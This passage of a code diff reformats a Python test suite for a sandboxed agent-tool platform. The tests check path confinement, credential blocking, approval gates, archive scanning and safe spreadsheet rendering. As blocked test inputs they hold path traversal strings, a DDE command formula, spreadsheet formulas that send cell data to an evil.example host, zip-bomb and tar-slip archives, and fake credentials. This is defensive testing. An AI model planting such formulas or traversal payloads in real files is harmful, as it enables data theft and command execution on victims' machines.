@@ -14,7 +14,9 @@ CSV = "issuer,notional\nNorthwind,25000000\nHarbor,40000000\nNorthwind,-10000000
 
 
 async def tool(core, stack, task_id: str, name: str, args: dict | None = None):
-    r = core.post(f"{stack['broker'].url}/v1/task-tokens", json={"task_id": task_id, "tool": f"sandbox.{name}"})
+    r = core.post(
+        f"{stack['broker'].url}/v1/task-tokens", json={"task_id": task_id, "tool": f"sandbox.{name}"}
+    )
     assert r.status_code == 200, r.text
     async with (
         httpx2.AsyncClient(headers={"Authorization": f"Bearer {r.json()['token']}"}, timeout=60) as http,
@@ -50,8 +52,17 @@ def task(core, stack, world):
 
 async def artifact(core, stack, space: str, epoch: int, label_ids: list[int], name: str, data: bytes) -> str:
     uri = await ArtifactStore().put(space, epoch, name, data)
-    r = core.post(f"{stack['session'].url}/v1/artifacts",
-                  json={"space_id": space, "epoch": epoch, "label_ids": label_ids, "uri": uri, "kind": "csv", "name": name})
+    r = core.post(
+        f"{stack['session'].url}/v1/artifacts",
+        json={
+            "space_id": space,
+            "epoch": epoch,
+            "label_ids": label_ids,
+            "uri": uri,
+            "kind": "csv",
+            "name": name,
+        },
+    )
     r.raise_for_status()
     return r.json()["artifact_id"]
 
@@ -62,14 +73,18 @@ def epoch_of(core, stack, space: str) -> int:
 
 async def test_load_compute_export_carries_labels(core, stack, world, task):
     t = task()
-    art = await artifact(core, stack, "room", epoch_of(core, stack, "room"), [world["credit"]], "positions.csv", CSV.encode())
+    art = await artifact(
+        core, stack, "room", epoch_of(core, stack, "room"), [world["credit"]], "positions.csv", CSV.encode()
+    )
     loaded = await tool(core, stack, t, "load_data", {"artifact_id": art})
     assert payload(loaded)["path"] == "data/positions.csv"
     assert world["credit"] in labels(loaded)
 
-    code = "import csv\nrows = list(csv.DictReader(open('data/positions.csv')))\n" \
-           "t = sum(int(r['notional']) for r in rows if r['issuer'] == 'Northwind')\nprint(t)\n" \
-           "open('out/total.txt','w').write(str(t)) if __import__('os').makedirs('out', exist_ok=True) is None else None\n"
+    code = (
+        "import csv\nrows = list(csv.DictReader(open('data/positions.csv')))\n"
+        "t = sum(int(r['notional']) for r in rows if r['issuer'] == 'Northwind')\nprint(t)\n"
+        "open('out/total.txt','w').write(str(t)) if __import__('os').makedirs('out', exist_ok=True) is None else None\n"
+    )
     ran = await tool(core, stack, t, "python", {"code": code})
     assert payload(ran)["stdout"].strip() == "15000000" and payload(ran)["exit_code"] == 0
     assert world["credit"] in labels(ran), "output carries what went in"
@@ -83,7 +98,9 @@ async def test_load_compute_export_carries_labels(core, stack, world, task):
 
 async def test_python_can_import_files_saved_in_the_work_folder(core, stack, world, task):
     t = task()
-    saved = await tool(core, stack, t, "write_file", {"path": "helpers.py", "content": "def double(x):\n    return 2 * x\n"})
+    saved = await tool(
+        core, stack, t, "write_file", {"path": "helpers.py", "content": "def double(x):\n    return 2 * x\n"}
+    )
     assert not saved.is_error, text(saved)
     ran = await tool(core, stack, t, "python", {"code": "from helpers import double\nprint(double(21))"})
     assert payload(ran)["exit_code"] == 0, payload(ran)["stderr"]
@@ -121,7 +138,13 @@ async def test_no_network_and_time_limits(core, stack, world, task):
 
     t = task()
     if shutil.which("unshare") is not None:
-        net = await tool(core, stack, t, "python", {"code": "import socket\nsocket.create_connection(('1.1.1.1', 443), timeout=3)\n"})
+        net = await tool(
+            core,
+            stack,
+            t,
+            "python",
+            {"code": "import socket\nsocket.create_connection(('1.1.1.1', 443), timeout=3)\n"},
+        )
         assert payload(net)["exit_code"] != 0
     slow = await tool(core, stack, t, "exec", {"command": "sleep 5", "timeout": 1})
     assert payload(slow)["timed_out"] is True
@@ -134,7 +157,6 @@ async def test_symlinks_and_credentials_are_blocked(core, stack, world, task):
         r = await tool(core, stack, t, name, {"path": "escaped.txt"})
         assert r.is_error and "work folder" in text(r), name
 
-    # Credential-like values must be refused on export.
     fake_jwt = "eyJhbGciOiJFUzI1NiJ9.eyJzdWIiOiJ0YXNrOnQxIn0.c2lnbmF0dXJlMTIzNDU2Nzg5MA"
     await tool(core, stack, t, "write_file", {"path": "leak.txt", "content": f"token={fake_jwt}"})
     exp = await tool(core, stack, t, "export", {"path": "leak.txt"})
@@ -144,15 +166,21 @@ async def test_symlinks_and_credentials_are_blocked(core, stack, world, task):
 
 async def test_paths_stay_in_the_work_folder(core, stack, world, task):
     t = task()
-    for name, args in [("read_file", {"path": "../../etc/passwd"}), ("write_file", {"path": "/etc/x", "content": "x"}),
-                       ("list_files", {"path": "../"}), ("export", {"path": "a/../../b"})]:
+    for name, args in [
+        ("read_file", {"path": "../../etc/passwd"}),
+        ("write_file", {"path": "/etc/x", "content": "x"}),
+        ("list_files", {"path": "../"}),
+        ("export", {"path": "a/../../b"}),
+    ]:
         r = await tool(core, stack, t, name, args)
         assert r.is_error and "work folder" in text(r), name
 
 
 async def test_background_jobs(core, stack, world, task):
     t = task()
-    started = await tool(core, stack, t, "exec", {"command": "echo begin; sleep 1; echo end", "background": True})
+    started = await tool(
+        core, stack, t, "exec", {"command": "echo begin; sleep 1; echo end", "background": True}
+    )
     job_id = payload(started)["job_id"]
     import asyncio
 
@@ -181,37 +209,50 @@ async def test_snapshot_restores_with_its_labels(core, stack, world, task):
 
 async def test_revocation_stops_the_sandbox(core, stack, world, task):
     s = stack["session"].url
-    core.post(f"{s}/v1/spaces", json={"kind": "private", "name": "Rev", "created_by": "ana", "members": ["ben"], "space_id": "rev"}).raise_for_status()
+    core.post(
+        f"{s}/v1/spaces",
+        json={"kind": "private", "name": "Rev", "created_by": "ana", "members": ["ben"], "space_id": "rev"},
+    ).raise_for_status()
     t = task(space="rev")
     r = core.post(f"{stack['broker'].url}/v1/task-tokens", json={"task_id": t, "tool": "sandbox.exec"})
     token = r.json()["token"]
-    core.post(f"{s}/v1/entitlements/events", json={"principal_id": "ben", "group_id": "credit", "op": "remove"}).raise_for_status()
+    core.post(
+        f"{s}/v1/entitlements/events", json={"principal_id": "ben", "group_id": "credit", "op": "remove"}
+    ).raise_for_status()
     async with (
         httpx2.AsyncClient(headers={"Authorization": f"Bearer {token}"}, timeout=60) as http,
         Client(streamable_http_client(f"{stack['sandbox'].url}/mcp", http_client=http)) as client,
     ):
         stopped = await client.call_tool("exec", {"command": "echo hi"})
     assert stopped.is_error and "access changed" in text(stopped)
-    core.post(f"{s}/v1/entitlements/events", json={"principal_id": "ben", "group_id": "credit", "op": "add"}).raise_for_status()
+    core.post(
+        f"{s}/v1/entitlements/events", json={"principal_id": "ben", "group_id": "credit", "op": "add"}
+    ).raise_for_status()
 
 
 def compliance_person(core, s) -> None:
     """Someone who may set approval rules and the platform's configuration."""
     core.post(
         f"{s}/v1/principals",
-        json={"principal_id": "sb_comp", "display_name": "Comp", "barrier": "public", "is_compliance": True, "groups": ["research"]},
+        json={
+            "principal_id": "sb_comp",
+            "display_name": "Comp",
+            "barrier": "public",
+            "is_compliance": True,
+            "groups": ["research"],
+        },
     ).raise_for_status()
     core.post(
         f"{s}/v1/roles", json={"principal_id": "sb_comp", "role": "compliance_admin", "scope_id": "*"}
     ).raise_for_status()
 
 
-async def test_snapshot_blocks_credentials_and_export_enforces_content_bound_policy_and_deny_regex(core, stack, world, task):
+async def test_snapshot_blocks_credentials_and_export_enforces_content_bound_policy_and_deny_regex(
+    core, stack, world, task
+):
     s = stack["session"].url
-    # Seed a platform_admin and compliance_admin for testing live platform_config & approval_policy.
     compliance_person(core, s)
 
-    # 1. Snapshot refuses credential-bearing files (cannot bypass _scan_export via snapshot).
     t_cred = task()
     fake_jwt = "eyJhbGciOiJFUzI1NiJ9.eyJzdWIiOiJ0YXNrOnQxIn0.c2lnbmF0dXJlMTIzNDU2Nzg5MA"
     await tool(core, stack, t_cred, "write_file", {"path": "secret.txt", "content": fake_jwt})
@@ -219,7 +260,6 @@ async def test_snapshot_blocks_credentials_and_export_enforces_content_bound_pol
     assert snap_blocked.is_error and "credential" in text(snap_blocked)
     await tool(core, stack, t_cred, "reset")
 
-    # 2. Live platform_config.export_deny_regex blocks matching sandbox exports!
     core.post(
         f"{s}/v1/config/platform",
         json={"actor": "sb_comp", "reason": "block canary", "export_deny_regex": "TOP-SECRET-999"},
@@ -227,9 +267,11 @@ async def test_snapshot_blocks_credentials_and_export_enforces_content_bound_pol
     try:
         import asyncio
 
-        await asyncio.sleep(2.2)  # expire 2s runtime_config cache
+        await asyncio.sleep(2.2)
         t_rx = task()
-        await tool(core, stack, t_rx, "write_file", {"path": "memo.txt", "content": "contains Top-Secret-999"})
+        await tool(
+            core, stack, t_rx, "write_file", {"path": "memo.txt", "content": "contains Top-Secret-999"}
+        )
         rx_blocked = await tool(core, stack, t_rx, "export", {"path": "memo.txt"})
         assert rx_blocked.is_error and "blocked export policy" in text(rx_blocked)
     finally:
@@ -239,7 +281,6 @@ async def test_snapshot_blocks_credentials_and_export_enforces_content_bound_pol
         ).raise_for_status()
         await tool(core, stack, t_rx, "reset")
 
-    # 3. Server-side declarative approval policy on sandbox.export is content-bound (prevents TOCTOU overwrite!).
     pol = core.post(
         f"{s}/v1/approval-policies",
         json={
@@ -257,20 +298,21 @@ async def test_snapshot_blocks_credentials_and_export_enforces_content_bound_pol
         first = await tool(core, stack, t, "export", {"path": "report.csv"})
         assert not first.is_error and first.meta["conclave"]["status"] == "approval_required"
         apr_id = first.meta["conclave"]["approval_id"]
-        # Approve both stages (Requester ana -> Compliance sb_comp).
         assert (
-            core.post(f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}).json()["status"]
+            core.post(
+                f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}
+            ).json()["status"]
             == "pending"
         )
         assert (
-            core.post(f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "sb_comp", "allow": True}).json()["status"]
+            core.post(
+                f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "sb_comp", "allow": True}
+            ).json()["status"]
             == "approved"
         )
-        # Re-calling export with unchanged file succeeds!
         ok_exp = await tool(core, stack, t, "export", {"path": "report.csv"})
         assert not ok_exp.is_error and payload(ok_exp)["artifact_id"].startswith("art_")
 
-        # Overwriting report.csv with DIFFERENT content invalidates the prior approval (content_sha256 changed)!
         await tool(core, stack, t, "write_file", {"path": "report.csv", "content": "tampered,999\n"})
         tampered = await tool(core, stack, t, "export", {"path": "report.csv"})
         assert not tampered.is_error and tampered.meta["conclave"]["status"] == "approval_required"
@@ -289,7 +331,6 @@ async def test_snapshot_zipbomb_symlink_tarslip_and_approval_gate(core, stack, t
 
     s = stack["session"].url
 
-    # 1. H2: Zip-bomb (tiny compressed 11 MB zero-file) & corrupt gzip are refused safely without OOM!
     bomb_buf = io.BytesIO()
     with tarfile.open(fileobj=bomb_buf, mode="w:gz") as tf:
         raw = b"\x00" * (MAX_SNAPSHOT_FILE_BYTES + 1024)
@@ -299,7 +340,6 @@ async def test_snapshot_zipbomb_symlink_tarslip_and_approval_gate(core, stack, t
     assert "size limit" in (_scan_tar_gz(bomb_buf.getvalue()) or "")
     assert "unreadable" in (_scan_tar_gz(b"\x1f\x8b\x08\x00corrupt-gzip-payload") or "")
 
-    # 2. H3: Symlinks and TarSlip (../) members inside snapshot archives are refused!
     sym_buf = io.BytesIO()
     with tarfile.open(fileobj=sym_buf, mode="w:gz") as tf:
         si = tarfile.TarInfo("evil-link")
@@ -315,7 +355,6 @@ async def test_snapshot_zipbomb_symlink_tarslip_and_approval_gate(core, stack, t
         tf.addfile(ti, io.BytesIO(b"hi"))
     assert "unsafe path" in (_scan_tar_gz(slip_buf.getvalue()) or "")
 
-    # 3. H3: sandbox.snapshot enforces declarative approval_policy (cannot bypass sandbox.* / sandbox.snapshot gate!).
     pol = core.post(
         f"{s}/v1/approval-policies",
         json={
@@ -329,16 +368,22 @@ async def test_snapshot_zipbomb_symlink_tarslip_and_approval_gate(core, stack, t
     ).json()
     try:
         t = task()
-        await tool(core, stack, t, "write_file", {"path": "clean.txt", "content": "benign snapshot content\n"})
+        await tool(
+            core, stack, t, "write_file", {"path": "clean.txt", "content": "benign snapshot content\n"}
+        )
         first = await tool(core, stack, t, "snapshot")
         assert not first.is_error and first.meta["conclave"]["status"] == "approval_required"
         apr_id = first.meta["conclave"]["approval_id"]
         assert (
-            core.post(f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}).json()["status"]
+            core.post(
+                f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}
+            ).json()["status"]
             == "pending"
         )
         assert (
-            core.post(f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "sb_comp", "allow": True}).json()["status"]
+            core.post(
+                f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "sb_comp", "allow": True}
+            ).json()["status"]
             == "approved"
         )
         ok_snap = await tool(core, stack, t, "snapshot")
@@ -355,16 +400,19 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
 
     s = stack["session"].url
     t = task()
-    art = await artifact(core, stack, "room", epoch_of(core, stack, "room"), [world["credit"]], "positions.csv", CSV.encode())
+    art = await artifact(
+        core, stack, "room", epoch_of(core, stack, "room"), [world["credit"]], "positions.csv", CSV.encode()
+    )
     await tool(core, stack, t, "load_data", {"artifact_id": art})
 
-    # Run a Python cell and verify clickable sandbox_cell evidence is recorded in core's read_log
-    # AND M12: credentials printed to stdout are redacted in citation evidence!
     ran = await tool(core, stack, t, "python", {"code": "print(25000000 - 10000000)\n"})
     assert payload(ran)["exit_code"] == 0
     cell_ref = payload(ran)["cell_ref"]
     assert cell_ref.startswith("cell-")
-    cite = core.get(f"{s}/v1/citations", params={"server": "sandbox", "object_ref": cell_ref, "viewer": "ana", "task_id": t})
+    cite = core.get(
+        f"{s}/v1/citations",
+        params={"server": "sandbox", "object_ref": cell_ref, "viewer": "ana", "task_id": t},
+    )
     assert cite.status_code == 200, cite.text
     assert cite.json()["kind"] == "sandbox_cell"
     assert "data/positions.csv" in cite.json()["evidence"]["inputs"]
@@ -373,31 +421,40 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
     cred_cell = await tool(core, stack, t, "python", {"code": "print('AKIAIOSFODNN7EXAMPLE')\n"})
     cred_cite = core.get(
         f"{s}/v1/citations",
-        params={"server": "sandbox", "object_ref": payload(cred_cell)["cell_ref"], "viewer": "ana", "task_id": t},
+        params={
+            "server": "sandbox",
+            "object_ref": payload(cred_cell)["cell_ref"],
+            "viewer": "ana",
+            "task_id": t,
+        },
     )
     assert cred_cite.status_code == 200
     assert "AKIAIOSFODNN7EXAMPLE" not in cred_cite.json()["evidence"]["stdout"]
     assert "REDACTED" in cred_cite.json()["evidence"]["stdout"]
 
-    # 1. Board-ready .xlsx financial model with LIVE safe Excel formulas + H5 formula injection neutralization
-    #    + L5 margin averaging + L6 calcPr fullCalcOnLoad + Provenance sheet + docProps/custom.xml!
     xlsx_args = {
         "format": "xlsx",
         "filename": "northwind_model.xlsx",
-        "title": "=HYPERLINK(\"https://evil.example\",\"Click\")",
+        "title": '=HYPERLINK("https://evil.example","Click")',
         "subtitle": "Board-ready exposure model",
         "tables": [
             {
                 "name": "Exposure Model",
                 "columns": ["Issuer", "Gross ($M)", "EBITDA Margin", "Net ($M)", "Untrusted Note"],
                 "rows": [
-                    ["=CMD|' /C calc'!A0", 25.0, 0.18, "=B7-10", '=WEBSERVICE("https://evil.example/?x="&B7)'],
+                    [
+                        "=CMD|' /C calc'!A0",
+                        25.0,
+                        0.18,
+                        "=B7-10",
+                        '=WEBSERVICE("https://evil.example/?x="&B7)',
+                    ],
                     ["Harbor", 40.0, 0.22, "=B8-5", "Clean note"],
                 ],
                 "total_row": True,
             }
         ],
-        "assumptions": [{"name": "Discount Rate", "value": 0.085, "note": "=HYPERLINK(\"https://evil\")"}],
+        "assumptions": [{"name": "Discount Rate", "value": 0.085, "note": '=HYPERLINK("https://evil")'}],
     }
     xlsx_res = await tool(core, stack, t, "render_deliverable", xlsx_args)
     assert not xlsx_res.is_error, text(xlsx_res)
@@ -407,7 +464,6 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
     art_rec = core.get(f"{s}/v1/artifacts/{xlsx_meta['artifact_id']}").json()
     assert world["credit"] in art_rec["label_ids"]
     xlsx_bytes = await ArtifactStore().get(art_rec["uri"])
-    # H4: Byte-determinism across renders!
     xlsx_res2 = await tool(core, stack, t, "render_deliverable", xlsx_args)
     art_rec2 = core.get(f"{s}/v1/artifacts/{payload(xlsx_res2)['artifact_id']}").json()
     assert await ArtifactStore().get(art_rec2["uri"]) == xlsx_bytes
@@ -421,18 +477,22 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
         assert "<f>B7-10</f>" in sheet1
         assert "<f>SUM(" in sheet1
         assert "<f>AVERAGE(" in sheet1, "L5: margin column should average in total row"
-        # H5: Dangerous formulas must NEVER appear inside <f> tags — escaped as plain strings!
         assert "<f>WEBSERVICE" not in sheet1 and "<f>HYPERLINK" not in sheet1 and "<f>CMD" not in sheet1
-        all_xml = sheet1 + zf.read("xl/worksheets/sheet2.xml").decode("utf-8") + (
-            zf.read("xl/sharedStrings.xml").decode("utf-8") if "xl/sharedStrings.xml" in names else ""
+        all_xml = (
+            sheet1
+            + zf.read("xl/worksheets/sheet2.xml").decode("utf-8")
+            + (zf.read("xl/sharedStrings.xml").decode("utf-8") if "xl/sharedStrings.xml" in names else "")
         )
         all_xml_unescaped = all_xml.replace("&apos;", "'").replace("&quot;", '"')
-        assert "'=WEBSERVICE" in all_xml_unescaped and "'=HYPERLINK" in all_xml_unescaped and "'=CMD" in all_xml_unescaped
+        assert (
+            "'=WEBSERVICE" in all_xml_unescaped
+            and "'=HYPERLINK" in all_xml_unescaped
+            and "'=CMD" in all_xml_unescaped
+        )
         assert "CONCLAVE VERIFIED" in all_xml_unescaped and t in all_xml_unescaped
         custom = zf.read("docProps/custom.xml").decode("utf-8")
         assert "ConclaveTaskId" in custom and t in custom and "extend-hq/duke-sheets" in custom
 
-    # Verify Extend-HQ DukeSheets evaluates every live formula accurately!
     import duke_sheets
 
     wb_eval = duke_sheets.Workbook.from_bytes(xlsx_bytes)
@@ -441,7 +501,6 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
     assert ws_eval.get_calculated_value("B9").as_number() == 65.0
     assert abs(ws_eval.get_calculated_value("C9").as_number() - 0.20) < 1e-6
 
-    # 2. M10: Board-ready .pptx IC Memo deck with slideMaster, slideLayout, theme, sldMasterIdLst & watermark!
     pptx_res = await tool(
         core,
         stack,
@@ -453,7 +512,10 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
             "title": "Northwind IC Memo",
             "subtitle": "Credit Committee",
             "sections": [
-                {"heading": "Executive Summary", "bullets": ["Net exposure $15.0M", "Covenant headroom 4.5%"]},
+                {
+                    "heading": "Executive Summary",
+                    "bullets": ["Net exposure $15.0M", "Covenant headroom 4.5%"],
+                },
                 {"heading": "Recommendation", "bullets": ["Maintain hold limit", "Review at Q4 close"]},
             ],
         },
@@ -475,7 +537,6 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
         slide2 = zf.read("ppt/slides/slide2.xml").decode("utf-8")
         assert "CONCLAVE VERIFIED" in slide2
 
-    # 3. M9: Multi-page .pdf IC Memo with WinAnsiEncoding & per-page CONCLAVE VERIFIED watermark!
     pdf_res = await tool(
         core,
         stack,
@@ -486,7 +547,10 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
             "filename": "northwind_ic_memo.pdf",
             "title": "Northwind IC Mémo",
             "sections": [
-                {"heading": f"Section {i}", "bullets": [f"Line {j} for résumé · metric {i}.{j}" for j in range(6)]}
+                {
+                    "heading": f"Section {i}",
+                    "bullets": [f"Line {j} for résumé · metric {i}.{j}" for j in range(6)],
+                }
                 for i in range(1, 10)
             ],
         },
@@ -500,7 +564,6 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
     assert b"CONCLAVE VERIFIED" in pdf_bytes
     assert t.encode() in pdf_bytes
 
-    # 4. Credential exfiltration inside a rendered deliverable is blocked by pre-render scan & _scan_zip_xml!
     cred_res = await tool(
         core,
         stack,
@@ -515,7 +578,6 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
     )
     assert cred_res.is_error and "credential" in text(cred_res).lower()
 
-    # 5. H4: Declarative approval policy on sandbox.render_deliverable completes reliably even across wall-clock seconds!
     pol = core.post(
         f"{s}/v1/approval-policies",
         json={
@@ -538,11 +600,14 @@ async def test_render_deliverable_xlsx_pptx_pdf_provenance_and_gates(core, stack
         assert not gated.is_error and gated.meta["conclave"]["status"] == "approval_required"
         apr_id = gated.meta["conclave"]["approval_id"]
         assert (
-            core.post(f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}).json()["status"]
+            core.post(
+                f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}
+            ).json()["status"]
             == "approved"
         )
         import asyncio
-        await asyncio.sleep(1.1)  # Cross a wall-clock second boundary to prove H4 determinism!
+
+        await asyncio.sleep(1.1)
         approved_res = await tool(
             core,
             stack,
@@ -562,10 +627,11 @@ async def test_extend_hq_office_mcp_tools_lifecycle_and_ifc(core, stack, world, 
     export_html, IFC taint propagation, credential blocking, and content-bound approval gating."""
     s = stack["session"].url
     t = task()
-    art = await artifact(core, stack, "room", epoch_of(core, stack, "room"), [world["credit"]], "positions.csv", CSV.encode())
+    art = await artifact(
+        core, stack, "room", epoch_of(core, stack, "room"), [world["credit"]], "positions.csv", CSV.encode()
+    )
     await tool(core, stack, t, "load_data", {"artifact_id": art})
 
-    # 1. Word (.docx) create -> inspect -> mutate (with tracked insertion & comment) -> export_html
     doc_create = await tool(
         core,
         stack,
@@ -600,7 +666,12 @@ async def test_extend_hq_office_mcp_tools_lifecycle_and_ifc(core, stack, world, 
             "output_path": "memos/northwind_v2.docx",
             "operations": [
                 {"op": "replace_text", "block_id": target_blk["id"], "find": "$15M", "replace": "$18M"},
-                {"op": "add_comment", "block_id": target_blk["id"], "text": "Approved by analyst", "author": "Ana"},
+                {
+                    "op": "add_comment",
+                    "block_id": target_blk["id"],
+                    "text": "Approved by analyst",
+                    "author": "Ana",
+                },
             ],
         },
     )
@@ -609,7 +680,6 @@ async def test_extend_hq_office_mcp_tools_lifecycle_and_ifc(core, stack, world, 
     doc_html = await tool(core, stack, t, "office_export_html", {"path": "memos/northwind_v2.docx"})
     assert not doc_html.is_error and "$18M" in payload(doc_html)["content"]
 
-    # 2. Excel (.xlsx) create -> mutate -> DukeSheets live formula recalculation!
     xl_create = await tool(
         core,
         stack,
@@ -619,7 +689,14 @@ async def test_extend_hq_office_mcp_tools_lifecycle_and_ifc(core, stack, world, 
             "format": "xlsx",
             "path": "models/nw.xlsx",
             "title": "NW Model",
-            "tables": [{"name": "Book", "columns": ["Line", "Amount"], "rows": [["TLA", 10.0], ["RCF", 5.0]], "total_row": True}],
+            "tables": [
+                {
+                    "name": "Book",
+                    "columns": ["Line", "Amount"],
+                    "rows": [["TLA", 10.0], ["RCF", 5.0]],
+                    "total_row": True,
+                }
+            ],
         },
     )
     assert not xl_create.is_error, text(xl_create)
@@ -640,13 +717,14 @@ async def test_extend_hq_office_mcp_tools_lifecycle_and_ifc(core, stack, world, 
     assert [a["version"] for a in saved] == [1, 2] and saved[0]["series_id"] == saved[1]["series_id"], (
         "saving the same file name again in a run must add a version, not a second file"
     )
-    xl_insp = await tool(core, stack, t, "office_inspect", {"path": "models/nw.xlsx", "sheet_name": "Financial Model"})
+    xl_insp = await tool(
+        core, stack, t, "office_inspect", {"path": "models/nw.xlsx", "sheet_name": "Financial Model"}
+    )
     assert not xl_insp.is_error
     total_row = next(r for r in payload(xl_insp)["sheets"][0]["rows"] if r["row"] == 9)
     total_cell = next(c for c in total_row["cells"] if c["cell"] == "B9")
     assert total_cell["calculated"] == 25.0
 
-    # 3. PowerPoint (.pptx) create -> inspect -> mutate -> verify via extend-slides
     ppt_create = await tool(
         core,
         stack,
@@ -676,19 +754,25 @@ async def test_extend_hq_office_mcp_tools_lifecycle_and_ifc(core, stack, world, 
     )
     assert not ppt_mut.is_error and payload(ppt_mut)["slide_count"] == 3
     ppt_html = await tool(core, stack, t, "office_export_html", {"path": "decks/ic.pptx"})
-    assert not ppt_html.is_error and "$25M" in payload(ppt_html)["content"] and "Refinancing wall 2028" in payload(ppt_html)["content"]
+    assert (
+        not ppt_html.is_error
+        and "$25M" in payload(ppt_html)["content"]
+        and "Refinancing wall 2028" in payload(ppt_html)["content"]
+    )
 
-    # 4. render_deliverable also supports Word .docx!
     rd_docx = await tool(
         core,
         stack,
         t,
         "render_deliverable",
-        {"format": "docx", "title": "Board Memo", "sections": [{"heading": "Thesis", "bullets": ["Solid cash flow"]}]},
+        {
+            "format": "docx",
+            "title": "Board Memo",
+            "sections": [{"heading": "Thesis", "bullets": ["Solid cash flow"]}],
+        },
     )
     assert not rd_docx.is_error and payload(rd_docx)["format"] == "docx"
 
-    # 5. Security: Credential injection inside office_mutate is blocked, AND forbidden space artifacts are hidden!
     cred_mut = await tool(
         core,
         stack,
@@ -701,11 +785,12 @@ async def test_extend_hq_office_mcp_tools_lifecycle_and_ifc(core, stack, world, 
     )
     assert cred_mut.is_error and "credential" in text(cred_mut).lower()
 
-    falcon_art = await artifact(core, stack, "room", epoch_of(core, stack, "room"), [world["falcon"]], "secret.docx", b"PK\x03\x04")
+    falcon_art = await artifact(
+        core, stack, "room", epoch_of(core, stack, "room"), [world["falcon"]], "secret.docx", b"PK\x03\x04"
+    )
     forb = await tool(core, stack, t, "office_inspect", {"artifact_id": falcon_art})
     assert forb.is_error and "isn't available" in text(forb)
 
-    # 6. Security: Content-bound approval policy on sandbox.office_mutate enforces approval and matches SHA-256 on retry!
     pol = core.post(
         f"{s}/v1/approval-policies",
         json={
@@ -732,7 +817,9 @@ async def test_extend_hq_office_mcp_tools_lifecycle_and_ifc(core, stack, world, 
         assert not gated.is_error and gated.meta["conclave"]["status"] == "approval_required"
         apr_id = gated.meta["conclave"]["approval_id"]
         assert (
-            core.post(f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}).json()["status"]
+            core.post(
+                f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}
+            ).json()["status"]
             == "approved"
         )
         ok_mut = await tool(
@@ -765,14 +852,19 @@ async def test_corporate_pptx_template_branding_icons_and_ifc_propagation(core, 
     t = task()
     ep = epoch_of(core, stack, "room")
 
-    # Create a real base corporate deck & convert to a .potx template with custom theme + logo
     base_deck, _ = create_pptx(
         title="Corporate Template",
         sections=[{"heading": "Sample Slide", "bullets": ["{{CLIENT_NAME}} overview"]}],
         provenance=DeliverableProvenance(
             space_id="sp_t", epoch=1, task_id="t0", root_task_id="r0", sources=[]
         ),
-        brand={"brand_name": "Acme Corp", "primary": "#003A70", "accent": "#C8102E", "heading_font": "Georgia", "body_font": "Arial"},
+        brand={
+            "brand_name": "Acme Corp",
+            "primary": "#003A70",
+            "accent": "#C8102E",
+            "heading_font": "Georgia",
+            "body_font": "Arial",
+        },
     )
     buf_potx = io.BytesIO()
     with zipfile.ZipFile(io.BytesIO(base_deck)) as zin, zipfile.ZipFile(buf_potx, "w") as zout:
@@ -790,12 +882,10 @@ async def test_corporate_pptx_template_branding_icons_and_ifc_propagation(core, 
     Image.new("RGB", (120, 40), (0, 58, 112)).save(img_buf, format="PNG")
     logo_bytes = img_buf.getvalue()
 
-    # Upload corporate template with `credit` label & forbidden logo with `falcon` label
     tpl_art = await artifact(core, stack, "room", ep, [world["credit"]], "acme_corp.potx", tpl_bytes)
     logo_art = await artifact(core, stack, "room", ep, [world["credit"]], "acme_logo.png", logo_bytes)
     falcon_tpl = await artifact(core, stack, "room", ep, [world["falcon"]], "secret_tpl.potx", tpl_bytes)
 
-    # 1. Inspect corporate .potx returns template_info!
     insp = await tool(core, stack, t, "office_inspect", {"artifact_id": tpl_art})
     assert not insp.is_error, text(insp)
     tinfo = payload(insp)["template_info"]
@@ -803,7 +893,6 @@ async def test_corporate_pptx_template_branding_icons_and_ifc_propagation(core, 
     assert tinfo["theme"]["major_font"] == "Georgia"
     assert world["credit"] in labels(insp)
 
-    # 2. Forbidden template artifact is refused with identical error
     forb_tpl = await tool(
         core,
         stack,
@@ -813,7 +902,6 @@ async def test_corporate_pptx_template_branding_icons_and_ifc_propagation(core, 
     )
     assert forb_tpl.is_error and "isn't available" in text(forb_tpl)
 
-    # 3. Credential injection inside brand.footer_text is blocked by DLP!
     dlp_brand = await tool(
         core,
         stack,
@@ -829,7 +917,6 @@ async def test_corporate_pptx_template_branding_icons_and_ifc_propagation(core, 
     )
     assert dlp_brand.is_error and "credential" in text(dlp_brand).lower()
 
-    # 4. Create branded deck from corporate .potx + labeled logo + icons + icon_grid + process + clone_slide!
     created = await tool(
         core,
         stack,
@@ -871,7 +958,6 @@ async def test_corporate_pptx_template_branding_icons_and_ifc_propagation(core, 
     assert c_meta["slide_count"] == 4
     assert world["credit"] in labels(created)
 
-    # 5. Mutate: duplicate_slide + add_icon + add_image (from artifact_id) + update_theme!
     mut = await tool(
         core,
         stack,
@@ -881,8 +967,23 @@ async def test_corporate_pptx_template_branding_icons_and_ifc_propagation(core, 
             "path": "decks/acme_board.pptx",
             "operations": [
                 {"op": "duplicate_slide", "slide_index": 1, "replacements": {"Northwind": "Harbor"}},
-                {"op": "add_icon", "slide_index": 2, "icon": "shield_check", "x_in": 0.7, "y_in": 0.5, "size_in": 0.5},
